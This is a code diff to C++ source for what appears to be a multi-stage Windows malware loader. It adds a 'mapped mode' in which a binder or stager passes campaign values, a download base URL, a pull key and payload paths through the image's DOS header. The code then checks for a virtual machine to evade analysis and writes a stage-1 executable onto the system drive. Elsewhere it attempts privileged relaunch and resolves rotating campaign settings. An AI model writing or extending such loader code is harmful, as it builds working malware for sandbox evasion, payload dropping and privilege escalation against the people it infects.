@@ -79,6 +79,13 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
         if (tokenEnv[0]) SetEnvironmentVariableW(tokenEnv, ctx->launchToken);
         if (attemptEnv[0]) SetEnvironmentVariableW(attemptEnv, L"1");
 
+        // Mapped mode: the loader-supplied image bytes ARE stage 1 — plant
+        // them directly. File mode: read self from disk and plant that.
+        if (ctx->stage1Pe && ctx->stage1PeSize) {
+            PlantFromMemory(ctx->stage1Pe, ctx->stage1PeSize, g_cfg.systemDrive);
+            return;  // unelevated instance always exits after the hand-off attempt
+        }
+
         TryPrivilegedLaunch();
         return;  // unelevated instance always exits after the hand-off attempt
     }
@@ -143,10 +150,31 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     if (!GetSystemDriveRoot(g_cfg.systemDrive, 4)) return 0;
     if (!GetVolumeSerial(g_cfg.systemDrive, g_cfg.volumeSerial, 16)) return 0;
 
+    StageContext ctx = {};
+
+    // Mapped mode: a loader (binder/stager) wrote this image's context into
+    // the DOS header before jumping in. Campaign values and the loader's
+    // stage-1 image bytes come from it — GitHub resolve and the manifest are
+    // skipped, the loader baked rotation-current values by construction.
+    if (StageContext* handed = TakeStageHandoff()) {
+        wcsncpy_s(ctx.launchToken, handed->launchToken, _TRUNCATE);
+        wcsncpy_s(ctx.baseUrl, handed->baseUrl, _TRUNCATE);
+        wcsncpy_s(ctx.pullKey, handed->pullKey, _TRUNCATE);
+        wcsncpy_s(ctx.buildId, handed->buildId, _TRUNCATE);
+        wcsncpy_s(ctx.stage2Path, handed->stage2Path, _TRUNCATE);
+        wcsncpy_s(ctx.hostPath, handed->hostPath, _TRUNCATE);
+        wcsncpy_s(ctx.dllPath, handed->dllPath, _TRUNCATE);
+        ctx.stage1Pe = handed->stage1Pe;
+        ctx.stage1PeSize = handed->stage1PeSize;
+
+        if (VmDetected()) return 0;
+        Stage1Entry(&ctx);
+        return 0;
+    }
+
     // Launch gate, presence first: no token, no run — before any network
     // traffic or write. The token comes from --rbh-run= or, on the elevated
     // re-entry, from the inherited RBH_RUN_TOKEN environment.
-    StageContext ctx = {};
     bool haveToken = ParseRunToken(ctx.launchToken, 64);
     if (!haveToken && !IsElevatedReEntry()) return 0;
 
